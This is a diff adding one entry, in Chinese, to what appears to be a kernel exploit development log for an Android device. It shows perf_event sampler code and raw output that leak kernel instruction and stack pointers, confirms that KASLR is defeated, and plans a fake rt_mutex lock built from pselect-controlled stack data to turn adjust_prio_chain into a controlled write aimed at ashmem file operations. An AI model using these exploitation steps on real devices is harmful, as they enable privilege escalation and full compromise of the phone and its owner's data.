@@ -1613,3 +1613,49 @@ x0 : 0000002000000000
 候选 3（本机优势）：用 syms.txt 里的静态符号做假 lock（地址 = text_base + offset 已知）；
         需要该处 +0x00 为 0、+0x20 有可控值（owner）
 ```
+
+## A157 ★★★★★★★★★★ 设备上 perf 采样成功：泄漏内核 IP（slide=0）与**内核栈指针**
+
+### 前提（本轮实测）
+```
+/proc/sys/kernel/perf_event_paranoid = -1     ← 完全放开
+perf_event_open rc=3 errno=0                  ← 可开采样器
+/dev/ashmem = crw-rw-rw- 10,84                 ← 可打开（PoC 主战场）
+```
+
+### 自写采样器（pf3.c，PERF_SAMPLE_IP|PERF_SAMPLE_REGS_INTR）
+```c
+pe.type=PERF_TYPE_SOFTWARE; pe.config=PERF_COUNT_SW_CPU_CLOCK;
+pe.sample_period=1000; pe.exclude_kernel=0;
+pe.sample_regs_intr=(1<<19)|(1<<20)|(1<<21)|(1<<31 /*SP*/)|(1<<32 /*PC*/);
+```
+### 原始输出（设备）
+```
+[pf3] fd=3 errno=0
+[smp] ip=0xffffff800838c98c abi=2 x19=0 x20=0xffffff80362a3be8 x21=0xffffff8008419e0c sp=0xffffff80362a3b30 pc=0xffffff800838c98c
+[smp] ip=0xffffff80083b00c4 abi=2 x19=0xffffffc1b4e58f40 x20=0xffffff80362a3ec0 x21=0xffffff8009bf8758 sp=0xffffff80362a3e40 pc=0xffffff80083b00c4
+[pf3] records=8 kernel_ip=2
+```
+### 校验（本机 syms.txt 解析运行时 IP）
+```
+0xffffff800838c98c = proc_sys_make_inode+0x8
+0xffffff80083b00c4 = ext4_orphan_get+0x1e0
+⇒ **KASLR slide = 0**（运行时地址 == 链接地址）⇒ target_c1q_419.h 里所有符号偏移可直接用
+```
+
+### ⇒ 解锁的能力
+```
+· 内核栈指针 sp 可泄漏 ⇒ 栈基 = sp & ~0x3fff ⇒ **waiter 地址 = 栈基 + 0x3c38 可计算**
+· 内核对内核栈的裸访问合法（不是用户页）⇒ 可以构造 **自引用假 lock**：
+     lock = waiter + 0x10（pselect 覆盖区起点）
+     则 lock->wait_lock(+0x00) ← fs+0x00、owner(+0x20) ← fs+0x20、waiters.rb_node(+0x08) ← fs+0x08
+     全部由 pselect 控制 ⇒ [5]/[6]/[7]/[11] 全在可控数据上执行
+· x19/x20 也常出现 slab/physmap 指针（如 0xffffffc1b4e58f40）⇒ 可用于 cred/task 定位
+```
+### 下一轮（具体）
+```
+1. 把 pf3 采样并入触发程序：在 W/M 线程内先采样自己的内核栈（要在同一个线程内做，取样后立刻 stamp）
+2. 用锁定的栈基计算 waiter，令 lock = waiter+0x10、owner = 毒值 0xdead…，验证 [6] 是否用我们的 owner
+   （若崩在 dead… 且 pc 在 adjust_prio_chain 的 [6]，则 owner 可控 ⇒ [11] 的 dequeue_pi 可拿受控写）
+3. 之后按 fops.c：把 [11] 的写目标对准 ashmem_misc.fops（或先做任意读）
+```
